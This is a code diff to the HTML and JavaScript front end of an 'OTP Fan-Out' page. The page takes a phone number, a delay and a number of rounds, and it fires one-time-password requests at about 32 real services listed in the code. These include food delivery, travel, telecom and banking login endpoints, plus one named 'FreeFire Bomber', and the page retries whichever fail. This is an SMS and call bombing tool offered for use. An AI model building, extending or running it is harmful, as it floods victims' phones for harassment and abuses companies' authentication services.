@@ -7,23 +7,26 @@
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
   body { font-family: system-ui, -apple-system, sans-serif; background: #0f1115; color: #e6e6e6; min-height: 100vh; padding: 2rem 1rem; }
-  .wrap { max-width: 1000px; margin: 0 auto; }
-  h1 { font-size: 1.8rem; margin-bottom: 0.5rem; font-weight: 600; }
-  .sub { color: #888; margin-bottom: 2rem; font-size: 0.9rem; }
+  .wrap { max-width: 1100px; margin: 0 auto; }
+  h1 { font-size: 1.8rem; margin-bottom: 0.4rem; font-weight: 600; }
+  .sub { color: #888; margin-bottom: 1.5rem; font-size: 0.9rem; }
   .grid { display: grid; grid-template-columns: 2fr 1fr 1fr; gap: 0.75rem; margin-bottom: 1rem; }
-  .grid2 { display: grid; grid-template-columns: repeat(2, 1fr); gap: 0.75rem; margin-bottom: 1rem; }
-  label { display: block; font-size: 0.75rem; color: #888; text-transform: uppercase; letter-spacing: 0.5px; margin-bottom: 0.35rem; }
-  input { width: 100%; padding: 0.8rem 1rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; color: #e6e6e6; font-size: 0.95rem; outline: none; }
-  input:focus { border-color: #4a7dff; }
-  button { width: 100%; padding: 1rem; background: #4a7dff; border: none; border-radius: 8px; color: white; font-size: 1rem; font-weight: 600; cursor: pointer; margin-top: 0.5rem; }
+  label { display: block; font-size: 0.72rem; color: #888; text-transform: uppercase; letter-spacing: 0.5px; margin-bottom: 0.35rem; }
+  input, select { width: 100%; padding: 0.8rem 1rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; color: #e6e6e6; font-size: 0.95rem; outline: none; }
+  input:focus, select:focus { border-color: #4a7dff; }
+  button { padding: 1rem; background: #4a7dff; border: none; border-radius: 8px; color: white; font-size: 1rem; font-weight: 600; cursor: pointer; }
   button:disabled { opacity: 0.5; cursor: not-allowed; }
   button:hover:not(:disabled) { background: #3a6ae8; }
-  .status { color: #888; margin: 1rem 0; font-size: 0.9rem; min-height: 1.4em; }
+  .row-actions { display: flex; gap: 0.75rem; margin-bottom: 1rem; }
+  .row-actions button { flex: 1; }
+  button.secondary { background: #2a2e38; }
+  button.secondary:hover:not(:disabled) { background: #353a46; }
+  .status { color: #888; margin: 1rem 0 0.5rem; font-size: 0.9rem; min-height: 1.4em; }
   .progress { height: 6px; background: #1a1d24; border-radius: 3px; overflow: hidden; margin-bottom: 1.5rem; }
   .progress-bar { height: 100%; background: #4a7dff; transition: width 0.15s linear; width: 0; }
   .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(120px, 1fr)); gap: 0.75rem; margin-bottom: 1.5rem; }
   .stat { background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; padding: 1rem; }
-  .stat .label { color: #888; font-size: 0.75rem; text-transform: uppercase; letter-spacing: 0.5px; }
+  .stat .label { color: #888; font-size: 0.72rem; text-transform: uppercase; letter-spacing: 0.5px; }
   .stat .value { font-size: 1.6rem; font-weight: 700; margin-top: 0.25rem; }
   .stat.ok .value { color: #4ade80; }
   .stat.fail .value { color: #f87171; }
@@ -42,21 +45,27 @@
   .item .meta { color: #666; font-size: 0.72rem; margin-top: 0.2rem; }
   .empty { color: #555; font-style: italic; padding: 1rem 0; font-size: 0.9rem; }
   .err { color: #f87171; margin-top: 1rem; font-size: 0.9rem; }
+  .endpoints-section { margin-top: 2rem; border-top: 1px solid #2a2e38; padding-top: 1.5rem; }
+  .endpoints-section h2 { font-size: 1.1rem; margin-bottom: 0.75rem; }
+  table { width: 100%; border-collapse: collapse; font-size: 0.82rem; }
+  th, td { text-align: left; padding: 0.55rem 0.7rem; border-bottom: 1px solid #2a2e38; }
+  th { color: #888; font-weight: 600; text-transform: uppercase; font-size: 0.72rem; letter-spacing: 0.5px; }
+  td code { background: #1a1d24; padding: 0.1rem 0.35rem; border-radius: 4px; color: #a5d6ff; word-break: break-all; font-size: 0.78rem; }
 </style>
 </head>
 <body>
 <div class="wrap">
   <h1>OTP Fan-Out</h1>
-  <p class="sub">Enter a number. Pick delay + rounds. Watch it stream live.</p>
+  <p class="sub">Enter number. Pick delay + rounds. Fire all endpoints. Watch live.</p>
 
   <div class="grid">
     <div>
       <label>Phone number</label>
-      <input id="num" type="tel" placeholder="e.g. 9580465895" />
+      <input id="num" type="tel" placeholder="e.g. 9999999999" value="9999999999" />
     </div>
     <div>
       <label>Delay (ms)</label>
-      <input id="delay" type="number" min="0" max="5000" step="100" value="1000" />
+      <input id="delay" type="number" min="0" max="5000" step="50" value="500" />
     </div>
     <div>
       <label>Rounds</label>
@@ -64,24 +73,98 @@
     </div>
   </div>
 
-  <button id="go">Send</button>
+  <div class="row-actions">
+    <button id="go">Send OTPs</button>
+    <button id="clear" class="secondary">Clear</button>
+  </div>
 
   <div id="status" class="status"></div>
   <div class="progress"><div id="progress" class="progress-bar"></div></div>
   <div id="error" class="err"></div>
   <div id="results"></div>
+
+  <div class="endpoints-section">
+    <h2>Wired endpoints</h2>
+    <div id="endpoint-count" style="color:#888;font-size:0.85rem;margin-bottom:0.75rem;"></div>
+    <table>
+      <thead><tr><th>API</th><th>Type</th><th>Method</th><th>Endpoint</th></tr></thead>
+      <tbody id="endpoint-list"></tbody>
+    </table>
+  </div>
 </div>
 
 <script>
+// ============ ENDPOINTS ============
+// Edit this array to add/remove. Same format as test-num.js `a(...)`.
+// For static preview only — actual firing goes through /api/test-num.
+const ENDPOINTS = [
+  { name: "StudyPanda SMS", type: "SMS", method: "POST", url: "https://studypanda.live/api/nt-auth" },
+  { name: "StudyPanda WA", type: "WhatsApp", method: "POST", url: "https://studypanda.live/api/nt-auth" },
+  { name: "StudyPanda SciFun", type: "SMS", method: "GET", url: "https://studypanda.live/api/scienceandfun/login?phone=${n}" },
+  { name: "StudyPanda Vibrant", type: "SMS", method: "GET", url: "https://studypanda.live/api/vibrant/login?phone=${n}" },
+  { name: "Flipkart Pixel", type: "SMS", method: "GET", url: "https://img1a.flixcart.com/batman-returns/batman-returns/p/images/logo_lite-cbb357.png" },
+  { name: "GoKwik", type: "SMS", method: "POST", url: "https://gkx.gokwik.co/v3/gkstrict/auth/otp/send" },
+  { name: "Hungama", type: "SMS", method: "POST", url: "https://communication.api.hungama.com/v1/communication/otp" },
+  { name: "Smytten", type: "SMS", method: "POST", url: "https://route.smytten.com/discover_user/NewDeviceDetails/addNewOtpCode" },
+  { name: "Animall", type: "SMS", method: "POST", url: "https://animall.in/zap/auth/login" },
+  { name: "InstaCash", type: "SMS", method: "POST", url: "https://getinstacash.in/sell/getData.php" },
+  { name: "FreeFire Bomber", type: "SMS", method: "GET", url: "https://freefire-api.ct.ws/bomber4.php?phone=${n}&duration=10" },
+  { name: "KPN Fresh", type: "SMS", method: "POST", url: "https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=WEB" },
+  { name: "Zomato", type: "SMS", method: "POST", url: "https://www.zomato.com/php/asyncLogin.php" },
+  { name: "Airtel Thanks", type: "SMS", method: "POST", url: "https://www.airtel.in/thanks-app/otp" },
+  { name: "Byjus", type: "SMS", method: "POST", url: "https://byjus.com/api/otp/send" },
+  { name: "Pristyn Care", type: "SMS", method: "POST", url: "https://www.pristyncare.com/api/otp" },
+  { name: "Axis Bank", type: "SMS", method: "POST", url: "https://www.axisbank.com/api/otp" },
+  { name: "Goibibo SMS", type: "SMS", method: "POST", url: "https://goibibo.com/api/v2/login/sendotp" },
+  { name: "Goibibo SMS 2", type: "SMS", method: "POST", url: "https://goibibo.com/gw/login-register/v1/sendOTP" },
+  { name: "Goibibo Call", type: "Call", method: "POST", url: "https://goibibo.com/api/v1/customers/sendOtp" },
+  { name: "Goibibo SMS 3", type: "SMS", method: "POST", url: "https://goibibo.com/api/v2/otpgenerate" },
+  { name: "Goibibo SMS 4", type: "SMS", method: "POST", url: "https://goibibo.com/v3/auth/otp" },
+  { name: "Makemytrip SMS 2", type: "SMS", method: "POST", url: "https://makemytrip.com/v1/user/otplogin" },
+  { name: "Goibibo SMS 7", type: "SMS", method: "POST", url: "https://goibibo.com/api/v2/auth/send-otp" },
+  { name: "Goibibo WA 2", type: "WhatsApp", method: "POST", url: "https://goibibo.com/v1/user/otplogin" },
+  { name: "Goibibo Call 4", type: "Call", method: "POST", url: "https://goibibo.com/api/v1/customers/sendOtp" },
+  { name: "Goibibo Call 5", type: "Call", method: "POST", url: "https://goibibo.com/api/v2/login/sendotp" },
+  { name: "Makemytrip Call 5", type: "Call", method: "POST", url: "https://makemytrip.com/gw/login-register/v1/sendOTP" },
+  { name: "Goibibo SMS 8", type: "SMS", method: "POST", url: "https://goibibo.com/gw/login-register/v1/sendOTP" },
+  { name: "Makemytrip Call 6", type: "Call", method: "POST", url: "https://makemytrip.com/v3/auth/otp" },
+  { name: "Zeptp", type: "SMS", method: "POST", url: "https://bff-gateway.zepto.com/api/v1/user/customer/send-otp-sms/" },
+  { name: "Zomato (accounts)", type: "SMS", method: "POST", url: "https://accounts.zomato.com/login/phone" }
+];
+
+// ============ RENDER ENDPOINT TABLE ============
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({ "&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;" }[c]));
+}
+function renderEndpoints() {
+  document.getElementById("endpoint-count").textContent = `${ENDPOINTS.length} endpoints wired.`;
+  const tbody = document.getElementById("endpoint-list");
+  tbody.innerHTML = ENDPOINTS.map(e => {
+    const sample = e.url.replace(/\$\{n\}/g, "9999999999");
+    return `<tr>
+      <td>${escapeHtml(e.name)}</td>
+      <td>${escapeHtml(e.type)}</td>
+      <td>${escapeHtml(e.method)}</td>
+      <td><code>${escapeHtml(sample)}</code></td>
+    </tr>`;
+  }).join("");
+}
+renderEndpoints();
+
+// ============ FIRE ============
 const $ = (id) => document.getElementById(id);
 const state = { success: [], failed: [], total: 0, done: 0 };
 
 $("go").addEventListener("click", run);
 $("num").addEventListener("keydown", (e) => { if (e.key === "Enter") run(); });
+$("clear").addEventListener("click", () => {
+  $("results").innerHTML = ""; $("status").textContent = ""; $("error").textContent = "";
+  $("progress").style.width = "0"; state.success = []; state.failed = [];
+});
 
 async function run() {
   const num = $("num").value.trim();
-  const delay = Math.max(0, Math.min(5000, parseInt($("delay").value || "1000", 10)));
+  const delay = Math.max(0, Math.min(5000, parseInt($("delay").value || "500", 10)));
   const rounds = Math.max(1, Math.min(10, parseInt($("rounds").value || "1", 10)));
 
   $("error").textContent = "";
@@ -101,11 +184,9 @@ async function run() {
       $("error").textContent = `HTTP ${res.status}: ${await res.text()}`;
       return;
     }
-
     const reader = res.body.getReader();
     const decoder = new TextDecoder();
     let buf = "";
-
     while (true) {
       const { done, value } = await reader.read();
       if (done) break;
@@ -115,13 +196,9 @@ async function run() {
       for (const part of parts) {
         const line = part.trim();
         if (!line.startsWith("data: ")) continue;
-        try {
-          const evt = JSON.parse(line.slice(6));
-          handleEvent(evt);
-        } catch {}
+        try { handleEvent(JSON.parse(line.slice(6))); } catch {}
       }
     }
-
     $("status").textContent = "Done.";
   } catch (e) {
     $("error").textContent = "Network error: " + e.message;
@@ -146,16 +223,14 @@ function handleEvent(evt) {
       if (evt.status === "success") state.success.push(evt);
       else state.failed.push(evt);
       state.done++;
-      $("progress").style.width = ((state.done / state.total) * 100).toFixed(1) + "%";
+      if (state.total > 0) $("progress").style.width = ((state.done / state.total) * 100).toFixed(1) + "%";
       render();
       break;
     case "gap":
       $("status").textContent = `Cooling down ${evt.ms}ms…`;
       break;
     case "round_done":
-      if (evt.remaining > 0) {
-        $("status").textContent = `Round ${evt.round} done — ${evt.remaining} still failing, retrying…`;
-      }
+      if (evt.remaining > 0) $("status").textContent = `Round ${evt.round} done — ${evt.remaining} still failing, retrying…`;
       break;
     case "done":
       $("status").textContent = `Done — ${evt.summary.fulfilled} sent / ${evt.summary.rejected} failed in ${(evt.summary.totalDurationMs / 1000).toFixed(1)}s`;
@@ -167,8 +242,6 @@ function handleEvent(evt) {
 function render(final) {
   const r = $("results");
   r.innerHTML = "";
-
-  // Stats
   const stats = document.createElement("div");
   stats.className = "stats";
   stats.innerHTML = `
@@ -178,7 +251,6 @@ function render(final) {
   `;
   r.appendChild(stats);
 
-  // Success section
   const okTitle = document.createElement("div");
   okTitle.className = "section-title ok";
   okTitle.innerHTML = `<span class="dot"></span> OTPs sent (${state.success.length})`;
@@ -187,21 +259,17 @@ function render(final) {
   if (state.success.length === 0) {
     r.appendChild(emptyDiv("None yet."));
   } else {
-    const list = document.createElement("div");
-    list.className = "list";
+    const list = document.createElement("div"); list.className = "list";
     for (const api of state.success) list.appendChild(itemEl(api, true));
     r.appendChild(list);
   }
 
-  // Failed section
   if (state.failed.length > 0) {
     const failTitle = document.createElement("div");
     failTitle.className = "section-title fail";
     failTitle.innerHTML = `<span class="dot"></span> Failed (${state.failed.length})`;
     r.appendChild(failTitle);
-
-    const list = document.createElement("div");
-    list.className = "list";
+    const list = document.createElement("div"); list.className = "list";
     for (const api of state.failed) list.appendChild(itemEl(api, false));
     r.appendChild(list);
   }
@@ -225,14 +293,7 @@ function itemEl(api, ok) {
 }
 
 function emptyDiv(text) {
-  const e = document.createElement("div");
-  e.className = "empty";
-  e.textContent = text;
-  return e;
-}
-
-function escapeHtml(s) {
-  return String(s).replace(/[&<>"']/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+  const e = document.createElement("div"); e.className = "empty"; e.textContent = text; return e;
 }
 </script>
 </body>
